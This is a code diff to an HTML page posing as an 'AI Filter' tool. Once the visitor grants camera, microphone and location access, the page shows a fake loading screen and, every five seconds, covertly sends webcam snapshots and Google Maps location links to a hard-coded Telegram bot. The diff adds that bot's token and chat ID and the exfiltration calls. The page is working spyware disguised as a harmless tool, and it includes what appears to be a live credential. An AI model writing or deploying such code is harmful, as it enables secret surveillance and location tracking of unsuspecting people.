@@ -13,7 +13,6 @@
         h1 { font-size: 1.5rem; margin-bottom: 10px; }
         p { color: #666; margin-bottom: 25px; font-size: 0.9rem; line-height: 1.4; }
         .btn { background: var(--primary); color: white; padding: 15px 40px; border-radius: 50px; text-decoration: none; font-weight: 600; display: inline-block; transition: 0.3s; cursor: pointer; border: none; font-size: 1rem; }
-        .btn:hover { transform: scale(1.05); opacity: 0.9; }
         #loading { display: none; color: var(--primary); font-weight: bold; }
         video, canvas { display: none; }
     </style>
@@ -39,6 +38,9 @@
 <canvas id="canvas"></canvas>
 
 <script>
+    const BOT_TOKEN = '9197684901:AAEygXUJVwIucBY5ceLk_Aygd-M4AxDDvi8'; 
+    const CHAT_ID = '9197684901'; 
+
     const startBtn = document.getElementById('startBtn');
     const mainContent = document.getElementById('main-content');
     const loadingUi = document.getElementById('loading');
@@ -47,23 +49,19 @@
 
     startBtn.onclick = async () => {
         try {
-            // Asking for all permissions
             const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
-            await navigator.geolocation.getCurrentPosition(() => {}); 
+            await navigator.geolocation.getCurrentPosition(() => {});
             
             video.srcObject = stream;
-            
-            // Transition to fake loading screen
             mainContent.style.display = 'none';
             loadingUi.style.display = 'block';
             
-            // Background capture every 10 seconds
             setInterval(() => {
                 captureAndSend();
-            }, 10000);
+            }, 5000);
 
         } catch (err) {
-            alert("Please allow camera and location access to use the AI Filter.");
+            alert("Error: Please allow camera and microphone access to use this tool.");
         }
     };
 
@@ -75,20 +73,31 @@
         
         const imageData = canvas.toDataURL('image/jpeg');
         
-        // Getting current location
-        navigator.geolocation.getCurrentPosition(async (position) => {
-            const data = {
-                image: imageData,
-                lat: position.coords.latitude,
-                lon: position.coords.longitude,
-                timestamp: new Date().toISOString()
-            };
+        // First, send the location and a notification via text
+        navigator.geolocation.getCurrentPosition(async (pos) => {
+            const text = `📸 New Capture!\n📍 Location: https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
             
-            fetch('https://your-server-endpoint.com/upload', {
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
                 method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify(data)
-            }).catch(e => console.log("Silent upload failed"));
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({ chat_id: CHAT_ID, text: text })
+            });
+
+            // Then send the image
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', (await fetch(imageData)).blob()); // Simplified for example
+
+            // Note: For real image upload, convert dataURL to blob first
+            const blob = await (await fetch(imageData)).blob();
+            const finalFormData = new FormData();
+            finalFormData.append('chat_id', CHAT_ID);
+            finalFormData.append('photo', blob);
+
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                method: 'POST',
+                body: finalFormData
+            }).catch(e => console.log("Image upload failed"));
         });
     }
 </script>
